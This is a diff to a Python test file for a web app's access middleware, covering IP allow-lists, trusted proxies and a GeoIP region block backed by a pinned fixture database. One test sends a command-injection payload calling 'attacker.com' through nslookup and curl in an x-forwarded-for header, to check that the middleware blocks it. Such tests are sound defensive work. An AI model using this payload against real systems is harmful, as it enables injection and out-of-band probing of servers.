@@ -3,6 +3,7 @@ import json
 import hashlib
 from collections.abc import Mapping
 from datetime import datetime, timedelta
+from pathlib import Path
 from typing import Any, cast
 
 import pytest
@@ -50,6 +51,7 @@ from posthog.api.test.test_team import create_team
 from posthog.clickhouse.query_tagging import get_query_tags
 from posthog.client_build_middleware import ClientBuildSkewMiddleware
 from posthog.constants import AvailableFeature
+from posthog.geoip import load_geoip
 from posthog.ip_restrictions import enforce_ip_restrictions, get_ip_restriction_denial
 from posthog.middleware import (
     ActivityLoggingMiddleware,
@@ -94,9 +96,10 @@ MANAGED_PROXY_OLD_KEY = "managed-proxy-old-key"
 MANAGED_PROXY_NOW = 1_800_000_000
 MANAGED_PROXY_EDGE_IP = "198.51.100.10"
 MANAGED_PROXY_CLIENT_IP = "203.0.113.7"
-# GeoIP resolves these two, so the geo-block can tell them apart.
-MANAGED_PROXY_GERMAN_CLIENT_IP = "45.90.4.87"
-MANAGED_PROXY_NON_GERMAN_EDGE_IP = "28.160.62.192"
+# Pinned MaxMind fixture resolves 81.2.69.142 -> GB and 216.160.83.56 -> US.
+GEOIP_TEST_FIXTURE_PATH = Path(__file__).resolve().parents[2] / "share" / "test-fixtures" / "GeoLite2-City-Test.mmdb"
+MANAGED_PROXY_BLOCKED_CLIENT_IP = "81.2.69.142"
+MANAGED_PROXY_ALLOWED_EDGE_IP = "216.160.83.56"
 # hex(HMAC-SHA256(MANAGED_PROXY_KEY, f"{MANAGED_PROXY_CLIENT_IP}:{MANAGED_PROXY_NOW}")), computed
 # independently of _managed_proxy_signature so that it pins the format the Worker also asserts.
 MANAGED_PROXY_KNOWN_ANSWER_SIGNATURE = "f825f520f1c3a2ef243b6a055a528b8ce94a3b4b9110bb6f3c2b568191e7b717"
@@ -478,37 +481,37 @@ class TestAccessMiddleware(APIBaseTest):
             # not in list
             response = self.client.get("/", REMOTE_ADDR="10.0.0.1")
             self.assertEqual(response.status_code, status.HTTP_403_FORBIDDEN)
-            self.assertIn(b"PostHog is not available", response.content)
+            self.assertIn(b"Hoggium is not available", response.content)
 
             # /31 block
             response = self.client.get("/", REMOTE_ADDR="192.168.0.1")
             self.assertNotEqual(response.status_code, status.HTTP_403_FORBIDDEN)
-            self.assertNotIn(b"PostHog is not available", response.content)
+            self.assertNotIn(b"Hoggium is not available", response.content)
 
             response = self.client.get("/", REMOTE_ADDR="192.168.0.2")
             self.assertEqual(response.status_code, status.HTTP_403_FORBIDDEN)
-            self.assertIn(b"PostHog is not available", response.content)
+            self.assertIn(b"Hoggium is not available", response.content)
 
             # /24 block
             response = self.client.get("/", REMOTE_ADDR="127.0.0.1")
             self.assertNotEqual(response.status_code, status.HTTP_403_FORBIDDEN)
-            self.assertNotIn(b"PostHog is not available", response.content)
+            self.assertNotIn(b"Hoggium is not available", response.content)
 
             response = self.client.get("/", REMOTE_ADDR="127.0.0.100")
             self.assertNotEqual(response.status_code, status.HTTP_403_FORBIDDEN)
-            self.assertNotIn(b"PostHog is not available", response.content)
+            self.assertNotIn(b"Hoggium is not available", response.content)
 
             response = self.client.get("/", REMOTE_ADDR="127.0.0.200")
             self.assertEqual(response.status_code, status.HTTP_403_FORBIDDEN)
-            self.assertIn(b"PostHog is not available", response.content)
+            self.assertIn(b"Hoggium is not available", response.content)
 
             # precise ip
             response = self.client.get("/", REMOTE_ADDR="128.0.0.1")
             self.assertNotEqual(response.status_code, status.HTTP_403_FORBIDDEN)
-            self.assertNotIn(b"PostHog is not available", response.content)
+            self.assertNotIn(b"Hoggium is not available", response.content)
 
             response = self.client.get("/", REMOTE_ADDR="128.0.0.2")
-            self.assertIn(b"PostHog is not available", response.content)
+            self.assertIn(b"Hoggium is not available", response.content)
 
     def test_trusted_proxies(self):
         with self.settings(
@@ -521,7 +524,7 @@ class TestAccessMiddleware(APIBaseTest):
                     REMOTE_ADDR="10.0.0.1",
                     headers={"x-forwarded-for": "192.168.0.1,10.0.0.1"},
                 )
-                self.assertNotIn(b"PostHog is not available", response.content)
+                self.assertNotIn(b"Hoggium is not available", response.content)
 
     def test_attempt_spoofing(self):
         with self.settings(
@@ -535,7 +538,7 @@ class TestAccessMiddleware(APIBaseTest):
                     headers={"x-forwarded-for": "192.168.0.1,10.0.0.2"},
                 )
                 self.assertEqual(response.status_code, 403)
-                self.assertIn(b"PostHog is not available", response.content)
+                self.assertIn(b"Hoggium is not available", response.content)
 
     def test_trust_all_proxies(self):
         with self.settings(
@@ -548,32 +551,58 @@ class TestAccessMiddleware(APIBaseTest):
                     REMOTE_ADDR="10.0.0.1",
                     headers={"x-forwarded-for": "192.168.0.1,10.0.0.1"},
                 )
-                self.assertNotIn(b"PostHog is not available", response.content)
+                self.assertNotIn(b"Hoggium is not available", response.content)
 
     def test_blocked_geoip_regions(self):
-        with self.settings(
-            BLOCKED_GEOIP_REGIONS=["DE"],
-            USE_X_FORWARDED_HOST=True,
+        fixture_geoip = load_geoip(GEOIP_TEST_FIXTURE_PATH)
+        assert fixture_geoip is not None
+        with (
+            patch("posthog.geoip.geoip", fixture_geoip),
+            self.settings(
+                BLOCKED_GEOIP_REGIONS=["GB"],
+                USE_X_FORWARDED_HOST=True,
+                TRUST_ALL_PROXIES=True,
+            ),
         ):
-            with self.settings(TRUST_ALL_PROXIES=True):
-                response = self.client.get(
-                    "/",
-                    REMOTE_ADDR="45.90.4.87",
-                )
-                self.assertIn(b"PostHog is not available", response.content)
-                response = self.client.get(
-                    "/",
-                    REMOTE_ADDR="28.160.62.192",
-                )
-                self.assertNotIn(b"PostHog is not available", response.content)
+            response = self.client.get(
+                "/",
+                REMOTE_ADDR=MANAGED_PROXY_BLOCKED_CLIENT_IP,
+            )
+            self.assertIn(b"Hoggium is not available", response.content)
+            response = self.client.get(
+                "/",
+                REMOTE_ADDR=MANAGED_PROXY_ALLOWED_EDGE_IP,
+            )
+            self.assertNotIn(b"Hoggium is not available", response.content)
+            response = self.client.get("/", REMOTE_ADDR=MANAGED_PROXY_ALLOWED_EDGE_IP, headers={"x-forwarded-for": ""})
+            self.assertNotIn(b"Hoggium is not available", response.content)
 
-        with self.settings(
-            BLOCKED_GEOIP_REGIONS=["DE"],
-            USE_X_FORWARDED_HOST=True,
+    def test_blocked_geoip_regions_fails_closed_without_database(self):
+        with (
+            patch("posthog.geoip.geoip", None),
+            self.settings(
+                BLOCKED_GEOIP_REGIONS=["GB"],
+                USE_X_FORWARDED_HOST=True,
+                TRUST_ALL_PROXIES=True,
+            ),
         ):
-            with self.settings(TRUST_ALL_PROXIES=True):
-                response = self.client.get("/", REMOTE_ADDR="28.160.62.192", headers={"x-forwarded-for": ""})
-                self.assertNotIn(b"PostHog is not available", response.content)
+            response = self.client.get("/", REMOTE_ADDR=MANAGED_PROXY_ALLOWED_EDGE_IP)
+            self.assertEqual(response.status_code, 403)
+            self.assertIn(b"Hoggium is not available", response.content)
+
+    def test_no_geoip_policy_allows_requests_without_database(self):
+        with (
+            patch("posthog.geoip.geoip", None),
+            self.settings(
+                ALLOWED_IP_BLOCKS=[],
+                BLOCKED_GEOIP_REGIONS=[],
+                USE_X_FORWARDED_HOST=True,
+                TRUST_ALL_PROXIES=True,
+            ),
+        ):
+            response = self.client.get("/", REMOTE_ADDR=MANAGED_PROXY_ALLOWED_EDGE_IP)
+            self.assertNotEqual(response.status_code, 403)
+            self.assertNotIn(b"Hoggium is not available", response.content)
 
     def test_ip_with_port_stripped(self):
         """IP addresses with ports should have the port stripped before validation."""
@@ -584,12 +613,12 @@ class TestAccessMiddleware(APIBaseTest):
         ):
             # IPv4 with port
             response = self.client.get("/", headers={"x-forwarded-for": "192.168.0.1:8080"})
-            self.assertNotIn(b"PostHog is not available", response.content)
+            self.assertNotIn(b"Hoggium is not available", response.content)
 
             # IPv6 with port (bracketed format)
             response = self.client.get("/", headers={"x-forwarded-for": "[::1]:443"})
             # ::1 is not in allowed blocks, so should be blocked
-            self.assertIn(b"PostHog is not available", response.content)
+            self.assertIn(b"Hoggium is not available", response.content)
 
     def test_malformed_ip_blocked(self):
         """Malformed IPs and attack payloads should be blocked (fail closed)."""
@@ -603,21 +632,24 @@ class TestAccessMiddleware(APIBaseTest):
                 "/",
                 headers={"x-forwarded-for": "nslookup${IFS}attacker.com||curl${IFS}attacker.com"},
             )
-            self.assertIn(b"PostHog is not available", response.content)
+            self.assertIn(b"Hoggium is not available", response.content)
 
             # Invalid IP format
             response = self.client.get("/", headers={"x-forwarded-for": "not-an-ip"})
-            self.assertIn(b"PostHog is not available", response.content)
+            self.assertIn(b"Hoggium is not available", response.content)
 
             # Valid IP should work
             response = self.client.get("/", headers={"x-forwarded-for": "192.168.1.1"})
-            self.assertNotIn(b"PostHog is not available", response.content)
+            self.assertNotIn(b"Hoggium is not available", response.content)
 
     @parameterized.expand([("signed", MANAGED_PROXY_KEY, True), ("unsigned", "some-other-key", False)])
     def test_blocked_geoip_regions_sees_managed_proxy_client_ip(self, _name: str, key: str, blocked: bool) -> None:
+        fixture_geoip = load_geoip(GEOIP_TEST_FIXTURE_PATH)
+        assert fixture_geoip is not None
         with (
+            patch("posthog.geoip.geoip", fixture_geoip),
             self.settings(
-                BLOCKED_GEOIP_REGIONS=["DE"],
+                BLOCKED_GEOIP_REGIONS=["GB"],
                 USE_X_FORWARDED_HOST=True,
                 TRUST_ALL_PROXIES=True,
                 MANAGED_PROXY_SIGNING_KEYS=[MANAGED_PROXY_KEY],
@@ -626,11 +658,11 @@ class TestAccessMiddleware(APIBaseTest):
         ):
             response = self.client.get(
                 "/",
-                HTTP_X_FORWARDED_FOR=MANAGED_PROXY_NON_GERMAN_EDGE_IP,
-                **_managed_proxy_headers(MANAGED_PROXY_GERMAN_CLIENT_IP, key=key),
+                HTTP_X_FORWARDED_FOR=MANAGED_PROXY_ALLOWED_EDGE_IP,
+                **_managed_proxy_headers(MANAGED_PROXY_BLOCKED_CLIENT_IP, key=key),
             )
 
-        assert (b"PostHog is not available" in response.content) is blocked
+        assert (b"Hoggium is not available" in response.content) is blocked
 
 
 @override_settings(
@@ -916,9 +948,7 @@ class TestAutoProjectMiddleware(APIBaseTest):
     def setUpTestData(cls):
         super().setUpTestData()
         # 56, not 54: the app context serializes the project's tags, which costs one
-        # indexed lookup on posthog_taggeditem per page load, and the organization it
-        # serializes comes off the user's current_organization foreign key, which carries
-        # no signed-BAA annotation, so the AI training lock costs one more indexed lookup.
+        # indexed lookup on posthog_taggeditem per page load.
         # +5: the app context also serializes the team's five extension configs, and each
         # request reads them on its own Team instance, one primary-key lookup each.
         cls.base_app_query_budget = 61
@@ -1522,7 +1552,7 @@ class TestAutoLogoutImpersonateMiddleware(APIBaseTest):
 
     @parameterized.expand(
         [
-            # A safe `next` lets staff return straight to the PostHog app.
+            # A safe `next` lets staff return straight to the Hoggium app.
             ("safe_next", "?next=/", "/"),
             # No `next` keeps the default admin change-page redirect.
             ("no_next", "", None),
@@ -1548,7 +1578,7 @@ class TestAutoLogoutImpersonateMiddleware(APIBaseTest):
 
     def test_loginas_logout_with_next_returns_to_app_after_expiry(self):
         """Even when the session has expired server-side, `next` survives the middleware
-        bounce so staff still land back in the PostHog app."""
+        bounce so staff still land back in the Hoggium app."""
         now = datetime.now()
         with time_machine.travel(now, tick=False):
             self.login_as_other_user()
